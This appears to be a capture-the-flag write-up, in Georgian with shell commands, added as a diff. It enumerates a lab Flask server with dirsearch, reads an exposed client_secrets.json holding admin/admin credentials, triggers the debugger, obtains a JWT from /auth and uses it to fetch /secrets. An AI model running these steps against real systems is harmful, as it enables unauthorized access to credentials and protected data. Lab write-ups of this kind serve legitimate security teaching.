@@ -1,0 +1,20 @@
+dirsearch -u http://34.179.142.63:31429/ -w /usr/share/wordlists/dirb/common.txt
+
+იმისათვის, რომ გავიაროთ ავტორიზაცია, გვჭირდება მომხმარებლის სახელი და პაროლი. ვამოწმებთ სერვერზე არსებულ JSON ფაილს
+curl http://34.179.142.63:31429/client_secrets.json                                                                                 
+{ "username": "admin", "password": "admin" }
+
+როდესაც ვცდილობთ /auth მისამართზე ცარიელი POST მოთხოვნის გაგზავნას, Flask-ის Debugger გვიჩვენებს კოდის ნაწილს.
+curl -X POST http://34.179.142.63:31429/auth
+
+შეცდომის ტექსტში ჩანს, რომ სისტემა იყენებს flask_jwt ბიბლიოთეკას და 
+მოელის მონაცემებს JWT_AUTH_USERNAME_KEY და JWT_AUTH_PASSWORD_KEY ფორმატში.
+
+ავტორიზაციის გასავლელად საჭიროა სერვერს გავუგზავნოთ JSON მონაცემები.
+curl -X POST http://34.179.142.63:31429/auth -H "Content-Type: application/json" -d '{"username":"admin","password":"admin"}'
+{
+  "access_token": "eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJleHAiOjE3ODI5MDA4NjgsImlhdCI6MTc4MjkwMDU2OCwibmJmIjoxNzgyOTAwNTY4LCJpZGVudGl0eSI6MX0.G1zyLbRCcIlYu7XhM4z7XWkTdIp6hIdhgX0C13YD4aU"
+}
+
+
+curl -H "Authorization: JWT eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJleHAiOjE3ODI5MDA4NjgsImlhdCI6MTc4MjkwMDU2OCwibmJmIjoxNzgyOTAwNTY4LCJpZGVudGl0eSI6MX0.G1zyLbRCcIlYu7XhM4z7XWkTdIp6hIdhgX0C13YD4aU" 34.179.142.63:31429/secrets
